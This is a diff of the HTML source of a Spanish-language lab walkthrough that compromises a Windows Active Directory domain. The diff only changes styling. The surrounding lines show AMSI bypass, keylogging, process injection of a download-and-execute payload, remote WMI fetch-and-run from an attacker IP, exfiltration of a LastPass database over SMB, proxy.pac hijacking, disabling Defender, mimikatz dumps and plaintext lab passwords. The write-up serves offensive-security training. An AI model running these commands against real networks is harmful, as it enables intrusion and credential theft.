@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -303,7 +302,7 @@ Feedbacks.exe: PE32 executable (console) Intel 80386 Mono/.Net assembly, for MS 
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ejecutarlo en una maquina windows nos pide una <code class="language-plaintext highlighter-rouge">key</code> que probablemente es el txt</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\pc1\Desktop> </span><span class="am">.\Feedbacks.exe  </span><span class="p">
 Key required.
 PS C:\Users\pc1\Desktop></span>
@@ -620,7 +619,7 @@ PS C:\Users\janderson\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Aunque el antivirus esta activo y el <a href="https://github.com/carlospolop/PEASS-ng/tree/master/winPEAS">winpeas</a> normal se borrara al subirlo podemos usar la version <code class="language-plaintext highlighter-rouge">ofuscada</code> de este para asi bypassearlo y se ejecute normalmente</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\janderson\Documents> </span><span class="am">upload </span><span class="p">winpeas_ofs.exe
 </span><span class="az">
 Info: Uploading winpeas_ofs.exe to C:\Users\janderson\Documents\winpeas_ofs.exe  
@@ -645,7 +644,7 @@ PS C:\Users\janderson\Documents> </span><span class="am">.\winpeas_ofs.exe</span
 </code></pre></div></div><br>
 
 <p class="plain-text">Lo primero que haremos despues de bypassear el <code class="language-plaintext highlighter-rouge">amsi</code> sera subir un <a href="https://github.com/ivan-sincek/keylogger">keylogger</a> que detectara todas las pulsaciones en la sesion y las guardara en un archivo <code class="language-plaintext highlighter-rouge">.log</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\janderson\Documents> </span><span class="am">Bypass-4MSI
 </span><span class="az">
 Info: Patching 4MSI, please be patient...
@@ -664,7 +663,7 @@ PS C:\Users\janderson\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Sin embargo, no podemos hacerlo desde el contexto actual sino <code class="language-plaintext highlighter-rouge">migrar</code> a un proceso de la sesión, para ello podemos usar <a href="https://github.com/EmpireProject/PSInject/">Invoke-PSInject</a>, sin embargo al intentar importarlo nos dice que la ejecucion <code class="language-plaintext highlighter-rouge">scripts</code> estan deshabilitada en el sistema</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\janderson\Documents> </span><span class="am">upload </span><span class="p">Invoke-PSInject.ps1
 </span><span class="az">
 Info: Uploading Invoke-PSInject.ps1 to C:\Users\janderson\Documents\Invoke-PSInject.ps1
@@ -714,7 +713,7 @@ cABvAHcAZQByAHMAaABlAGwAbAAgAC0AYwAgACcASQBXAFIAIAAxADkAMgAuADEANgA4AC4AMQAyADUA
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora tomaremos el <code class="language-plaintext highlighter-rouge">pid</code> de proceso de la sesion donde inyectaremos el payload, en este caso usaremos el proceso <code class="language-plaintext highlighter-rouge">RuntimeBroker</code> que pertenece al pid <code class="language-plaintext highlighter-rouge">2852</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\janderson\Documents> </span><span class="am">Get-Process </span><span class="p">RuntimeBroker
 
 Handles  NPM(K)    PM(K)      WS(K)     CPU(s)     Id  SI ProcessName
@@ -737,7 +736,7 @@ PS C:\Users\janderson\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Finalmente usamos la funcion <code class="language-plaintext highlighter-rouge">Invoke-PSInject</code> que importamos antes para inyectar nuestro payload en base64 en el pid <code class="language-plaintext highlighter-rouge">2852</code> perteneciente al proceso RuntimeBroker</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\janderson\Documents> </span><span class="am">Invoke-PSInject </span><span class="c1">-Procid </span><span class="p">2852 </span><span class="c1">-PoshCode </span><span class="p">cABvAHcAZQByAHMAaABlAGwAbAAgAC0AYwAgACcASQBXAFIAIAAxADkAMgAuADEANgA4AC4AMQAyADUALgAxADMANQA6ADgAMAA4ADAALwBwAG8AYwBhAHQALgBwAHMAMQAgAHwAIABJAEUAWAAnAA==  
 PS C:\Users\janderson\Documents></span>
 </code></pre></div></div><br>
@@ -761,12 +760,12 @@ PS C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Bajo el contexto del proceso <code class="language-plaintext highlighter-rouge">RuntimeBroker</code> ahora podemos ejecutar el <code class="language-plaintext highlighter-rouge">keylogger</code> que subimos antes y dejarlo corriendo en espera de <code class="language-plaintext highlighter-rouge">pulsaciones</code> de la sesion</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\janderson\Documents> </span><span class="am">.\Keylogger_x64.exe  </span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Despues de algunos segundos que se reinicia la sesion de <code class="language-plaintext highlighter-rouge">putty</code> y el usuario ingresa la contraseña logramos detectar las pulsaciones y por lo tanto la <code class="language-plaintext highlighter-rouge">contraseña</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\janderson\Documents> </span><span class="am">type </span><span class="p">Keylogger_x64.log  
 (03^69<@BHM*/KY4z[ENTER]
 PS C:\Users\janderson\Documents></span>
@@ -827,7 +826,7 @@ Saved as: shell.exe</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Tenemos otro problema y es que si subimos el <code class="language-plaintext highlighter-rouge">exe</code> malicioso automaticamente el <code class="language-plaintext highlighter-rouge">antivirus</code> lo detecta como amenaza y borra todo su contenido, lo deja con <code class="language-plaintext highlighter-rouge">0</code> bytes</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\janderson\Documents> </span><span class="am">upload </span><span class="p">shell.exe
 </span><span class="az">
 Info: Uploading shell.exe to C:\Users\janderson\Documents\shell.exe  
@@ -875,7 +874,7 @@ PS C:\Users\janderson\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Subimos el exe que nos creo <code class="language-plaintext highlighter-rouge">ebowla</code> y al ejecutarlo envia la sesion sin problemas</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\janderson\Documents> </span><span class="am">.\shell_ofs.exe  
 </span><span class="p">PS C:\Users\janderson\Documents></span>
 </code></pre></div></div><br>
@@ -1035,7 +1034,7 @@ PS C:\Users\rrodriguez\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El usuario tiene acceso a <code class="language-plaintext highlighter-rouge">WmiMonitor</code> por lo que podemos pensar que puede hacer cosas con el como obtener acceso remoto a otro <code class="language-plaintext highlighter-rouge">equipo</code> que sea parte del dominio</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Program Files (x86)\SolarWinds> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Program Files (x86)\SolarWinds
@@ -1048,7 +1047,7 @@ PS C:\Program Files (x86)\SolarWinds></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al definir las credenciales del usuario <code class="language-plaintext highlighter-rouge">rrodriguez</code> e invocar un comando mediante <code class="language-plaintext highlighter-rouge">WMI</code> hacia el equipo <code class="language-plaintext highlighter-rouge">GELUS</code> parece que se ejecuta sin denegarnos el acceso</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\rrodriguez\Documents> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'I@mabArb13g1rl1n@barbi3w0rld' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\Users\rrodriguez\Documents> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'roundsoft.local\rrodriguez'</span><span class="p">, </span><span class="ve">$SecPassword</span><span class="p">)
 PS C:\Users\rrodriguez\Documents> </span><span class="am">Invoke-WmiMethod </span><span class="c1">-ComputerName </span><span class="p">GELUS </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Path </span><span class="p">win32_process </span><span class="c1">-Name </span><span class="p">Create </span><span class="c1">-ArgumentList </span><span class="p">(</span><span class="az">'whoami'</span><span class="p">)  
@@ -1071,7 +1070,7 @@ PS C:\Users\rrodriguez\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El equipo <code class="language-plaintext highlighter-rouge">GELUS</code> si tiene conexion directa con nosotros, asi que podemos aprovechar el script <code class="language-plaintext highlighter-rouge">pocat.ps1</code> de antes para abrir un listener en el puerto <code class="language-plaintext highlighter-rouge">4444</code> con una powershell, para ello hacemos la peticion con <code class="language-plaintext highlighter-rouge">IWR</code> y la interpretamos con <code class="language-plaintext highlighter-rouge">IEX</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\rrodriguez\Documents> </span><span class="am">Invoke-WmiMethod </span><span class="c1">-ComputerName </span><span class="p">GELUS </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Path </span><span class="p">win32_process </span><span class="c1">-Name </span><span class="p">Create </span><span class="c1">-ArgumentList </span><span class="p">(</span><span class="az">'powershell -c "IWR 10.10.14.10/pocat.ps1 | IEX"'</span><span class="p">)  
 PS C:\Users\rrodriguez\Documents></span>
 </code></pre></div></div><br>
@@ -1096,7 +1095,7 @@ PS C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En el directorio <code class="language-plaintext highlighter-rouge">Downloads</code> de rrodriguez encontramos un exe de <code class="language-plaintext highlighter-rouge">ChromeSetup</code> que se usa para instalar <code class="language-plaintext highlighter-rouge">chrome</code> por lo que podemos suponer que este esta instalado</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\rrodriguez\Downloads> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Users\rrodriguez\Downloads
@@ -1109,7 +1108,7 @@ PS C:\Users\rrodriguez\Downloads></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Navegando entre archivos encontramos un archivo llamado <code class="language-plaintext highlighter-rouge">1</code> de una extension la cual buscando el nombre de la carpeta nos encontramos con que es <code class="language-plaintext highlighter-rouge">LastPass</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\rrodriguez\Downloads> </span><span class="am">dir </span><span class="az">'C:\Users\rrodriguez\AppData\Local\Google\Chrome\User Data\Default\databases\chrome-extension_hdokiejnpimakedhajhdlcegeplioahd_0'</span><span class="p">  
 
     Directory: C:\Users\rrodriguez\AppData\Local\Google\Chrome\User Data\Default\databases\chrome-extension_hdokiejnpimakedhajhdlcegeplioahd_0
@@ -1122,7 +1121,7 @@ PS C:\Users\rrodriguez\Downloads></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para descargarlo podemos copiarlo a un servidor <code class="language-plaintext highlighter-rouge">smb</code> creado en nuestro equipo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\rrodriguez\Downloads> </span><span class="am">cp </span><span class="az">'C:\Users\rrodriguez\AppData\Local\Google\Chrome\User Data\Default\databases\chrome-extension_hdokiejnpimakedhajhdlcegeplioahd_0\1' </span><span class="p">\\10.10.14.10\user\1  
 PS C:\Users\rrodriguez\Downloads></span>
 </code></pre></div></div><br>
@@ -1187,7 +1186,7 @@ INFO: Compressing output into 20230825230949_bloodhound.zip</span>
 <a href="/endgames/rpg/21.png" target="_blank"><div><p><img src="/endgames/rpg/21.png"></p></div></a>
 
 <p class="plain-text">Podemos partir buscando por rutas con los usuarios que formen parte del grupo <code class="language-plaintext highlighter-rouge">Developers</code> ya que estos son administradores locales en el equipo <code class="language-plaintext highlighter-rouge">LUX</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\janderson\Documents> </span><span class="am">net </span><span class="p">localgroup Administrators
 
 Alias name     Administrators
@@ -1219,7 +1218,7 @@ PS C:\Users\janderson\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al tener <code class="language-plaintext highlighter-rouge">GenericAll</code> sobre estos tambien podemos habilitarlos, subimos <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1">PowerView</a> a una maquina y con la credencial de <code class="language-plaintext highlighter-rouge">ruby_adm</code> habilitamos al usuario <code class="language-plaintext highlighter-rouge">lthomson</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\rrodriguez\Documents> </span><span class="am">Import-Module </span><span class="p">.\PowerView.ps1
 PS C:\Users\rrodriguez\Documents> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'b3aut1fu1_lyk_@_g3m!' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\Users\rrodriguez\Documents> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'roundsoft.local\ruby_adm'</span><span class="p">, </span><span class="ve">$SecPassword</span><span class="p">)  
@@ -1260,7 +1259,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El usuario <code class="language-plaintext highlighter-rouge">yamano</code> toene instalado <code class="language-plaintext highlighter-rouge">WinSCP</code> en su version de escritorio por lo que es muy probable que sus credenciales se hayan guardado en los <code class="language-plaintext highlighter-rouge">registros</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\yamano\AppData\Local\Programs\WinSCP> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Users\yamano\AppData\Local\Programs\WinSCP
@@ -1284,7 +1283,7 @@ PS C:\Users\yamano\AppData\Local\Programs\WinSCP></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Iniciaremos descargando el archivo <code class="language-plaintext highlighter-rouge">NTUSER.DAT</code> del usuario yamano para analizarlo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\yamano> </span><span class="am">download </span><span class="p">NTUSER.DAT NTUSER.DAT
 </span><span class="az">
 Info: Downloading C:\Users\yamano\NTUSER.DAT to NTUSER.DAT
@@ -1298,7 +1297,7 @@ PS C:\Users\yamano></span>
 <a href="/endgames/rpg/31.png" target="_blank"><div><p><img src="/endgames/rpg/31.png"></p></div></a>
 
 <p class="plain-text">Usando <a href="https://github.com/anoopengineer/winscppasswd">winscppasswd</a> podemos decifrar la contraseña en base a los datos que obtenemos en el <code class="language-plaintext highlighter-rouge">registro</code> de winscp, obtenemos una contraseña en texto plano</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\pc1\Desktop> </span><span class="am">.\winscppasswd.exe </span><span class="p">192.168.125.135 yamano A35C7059DC0FAE8584253D313D32336D656E726D6A64726D6E69726D6F691D2E6B03350F033A1C32281C2F286D3F033E6F3D292825  
 Ar7_iS_f@nt@st1c_b3auty
 PS C:\Users\pc1\Desktop></span>
@@ -1320,7 +1319,7 @@ PS C:\Users\pc1\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Sin embargo utilizando <a href="https://github.com/antonioCoco/RunasCs">Invoke-RunasCs</a> logramos ejecutar comandos como este usuario localmente en el equipo <code class="language-plaintext highlighter-rouge">GELUS</code>, en este caso un simple whoami para probar</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\rrodriguez\Documents> </span><span class="am">curl </span><span class="p">10.10.14.10/Invoke-RunasCs.ps1</span><span class="c1"> -o </span><span class="p">Invoke-RunasCs.ps1  
 PS C:\Users\rrodriguez\Documents> </span><span class="am">Import-Module</span><span class="p"> .\Invoke-RunasCs.ps1
 PS C:\Users\rrodriguez\Documents> </span><span class="am">Invoke-RunasCs </span><span class="p">yamano Ar7_iS_f@nt@st1c_b3auty whoami
@@ -1329,7 +1328,7 @@ PS C:\Users\rrodriguez\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Utilizando el parametro <code class="language-plaintext highlighter-rouge">-Remote</code> del propio RunasCs nos enviamos una <code class="language-plaintext highlighter-rouge">powershell</code> aprovechando que tenemos conexion directa con nuestro equipo desde aqui</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\rrodriguez\Documents> </span><span class="am">Invoke-RunasCs </span><span class="p">yamano Ar7_iS_f@nt@st1c_b3auty powershell </span><span class="c1">-Remote </span><span class="p">10.10.14.10:443
 [+] Running in session 0 with process function CreateProcessWithTokenW()
 [+] Using Station\Desktop: Service-0x0-27fbfef$\Default
@@ -1352,7 +1351,7 @@ PS C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Navegando el directorio <code class="language-plaintext highlighter-rouge">inetpub</code> encontramos un archivo <code class="language-plaintext highlighter-rouge">proxy.pac</code> que almacena informacion sobre que a proxy redirigir mediante un script en <code class="language-plaintext highlighter-rouge">JavaScript</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\inetpub\altroot\pac_testing> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\inetpub\altroot\pac_testing
@@ -1371,7 +1370,7 @@ PS C:\inetpub\altroot\pac_testing></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Este archivo puede ser modificado por el grupo <code class="language-plaintext highlighter-rouge">Infra</code>, al cual el usuario <code class="language-plaintext highlighter-rouge">yamano</code> como el que estamos actualmente pertenece, asi que podemos <code class="language-plaintext highlighter-rouge">escribir</code> en el</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\inetpub\altroot\pac_testing> </span><span class="am">icacls </span><span class="p">proxy.pac
 proxy.pac ROUNDSOFT\Infra:(W)
           ROUNDSOFT\Infra:(I)(RX)
@@ -1408,7 +1407,7 @@ PS C:\inetpub\altroot\pac_testing></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Modificamos el archivo <code class="language-plaintext highlighter-rouge">proxy.pac</code> para que tome como proxy nuestro host por el puerto <code class="language-plaintext highlighter-rouge">3128</code> donde esta en escucha responder que forzara una <code class="language-plaintext highlighter-rouge">autenticacion</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\inetpub\altroot\pac_testing> </span><span class="am">echo </span><span class="az">'function FindProxyForURL(url, host){ return "PROXY 10.10.14.10:3128; DIRECT"; }' </span><span class="p">> proxy.pac  
 PS C:\inetpub\altroot\pac_testing> </span><span class="am">type </span><span class="p">proxy.pac
 function FindProxyForURL(url, host){ return "PROXY 10.10.14.10:3128; DIRECT"; }
@@ -1445,7 +1444,7 @@ Session completed.</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Curiosamente el usuario <code class="language-plaintext highlighter-rouge">AThomson</code> es un administrador local en el equipo <code class="language-plaintext highlighter-rouge">GELUS</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\yamano\Documents> </span><span class="am">net </span><span class="p">localgroup Administrators
 Alias name     Administrators
 Comment        Administrators have complete and unrestricted access to the computer/domain  
@@ -1495,7 +1494,7 @@ PS C:\Users\Administrator\Documents></span>
 <h4 class="post-title">RPG{WhY_w0rK_h@rD_Wh3N_U_c@N_d3l3g@7e?}</h4><br>
 
 <p class="plain-text">Para evitar problemas ya que somos administradores desactivaremos el <code class="language-plaintext highlighter-rouge">antivirus</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Set-MpPreference </span><span class="c1">-DisableRealTimeMonitoring </span><span class="ve">$true </span><span class="c1">-DisableIOAVProtection </span><span class="ve">$true</span><span class="p">
 PS C:\Users\Administrator\Documents> </span><span class="am">cmd</span><span class="p"> /c </span><span class="az">"C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.2004.6-0\MpCmdRun.exe" </span><span class="c1">-RemoveDefinitions -All  </span><span class="p">
 
@@ -1511,7 +1510,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Subimos <code class="language-plaintext highlighter-rouge">mimikatz</code> y dumpeamos las <code class="language-plaintext highlighter-rouge">logonpasswords</code>, encontramos varios hashes interesantes, pero resalta uno que antes no teniamos y es el hash del usuario <code class="language-plaintext highlighter-rouge">jops</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">upload </span><span class="p">mimikatz.exe
 </span><span class="az">
 Info: Uploading mimikatz.exe to C:\Users\Administrator\Documents\mimikatz.exe
@@ -1780,7 +1779,7 @@ PS C:\></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para eliminar la <code class="language-plaintext highlighter-rouge">restriccion</code> de <code class="language-plaintext highlighter-rouge">smb</code> basta con eliminar al usuario <code class="language-plaintext highlighter-rouge">Administrator</code> del grupo global <code class="language-plaintext highlighter-rouge">Protected Users</code> haciendo uso del comando <code class="language-plaintext highlighter-rouge">net group /del</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\> </span><span class="am">net </span><span class="p">group </span><span class="az">"Protected Users" </span><span class="p">Administrator /del  
 The command completed successfully.
 
@@ -1869,7 +1868,7 @@ C:\Windows\system32></span>
 </span><span class="az">RDP         </span><span class="p">lux.roundsoft.local 445    LUX              </span><span class="ve">[+] </span><span class="p">RDP enabled successfully</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">New-ItemProperty </span><span class="c1">-Path </span><span class="az">"HKLM:\System\CurrentControlSet\Control\LSA" </span><span class="c1">-Name </span><span class="p">DisableRestrictAdmin </span><span class="c1">-Value </span><span class="p">0 </span><span class="c1">-PropertyType </span><span class="p">DWORD  
 
 DisableRestrictAdmin : 0
